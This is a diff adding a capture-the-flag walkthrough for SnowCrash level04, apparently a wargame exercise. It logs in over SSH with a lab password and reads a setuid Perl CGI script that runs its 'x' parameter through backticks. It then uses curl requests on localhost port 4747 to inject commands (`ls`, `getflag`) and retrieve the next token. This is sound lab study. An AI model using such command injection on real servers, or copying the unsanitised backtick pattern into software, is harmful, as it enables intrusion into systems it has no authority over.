@@ -1,0 +1,45 @@
+#log with SSH on localhost or IP shown on network
+ssh level04@127.0.0.1 -p 4242
+
+# LOGIN
+Login: level04
+password : qi0maab88jeaj46qoumi7maus
+
+#Find password then login on flagXX and getflag
+su flag04
+getflag
+
+#get the token given for next lvl password
+
+***********************************
+
+level04@SnowCrash:~$ users
+level00 level01 level02
+level04@SnowCrash:~$ groups
+level04 users
+
+level04@SnowCrash:~$ ls -lR
+.:
+total 4
+-rwsr-sr-x 1 flag04 level04 152 Mar  5  2016 level04.pl
+
+#We got a pearl script with exe flag04 rights
+level04@SnowCrash:~$ cat level04.pl
+#!/usr/bin/perl
+# localhost:4747
+use CGI qw{param};
+print "Content-type: text/html\n\n";
+sub x {
+  $y = $_[0];
+  print `echo $y 2>&1`;
+}
+x(param("x"));
+
+#it will echo x var, we have to send cmd on HTTP GET request with curl on port 4747
+level04@SnowCrash:~$ curl 'localhost:4747?x=`ls`'
+level04.pl
+level04@SnowCrash:~$ curl 'localhost:4747?x=`getflag`'
+Check flag.Here is your token : ne2searoevaevoem4ov4ar8ap
+
+# switch level to 05 :
+su level05
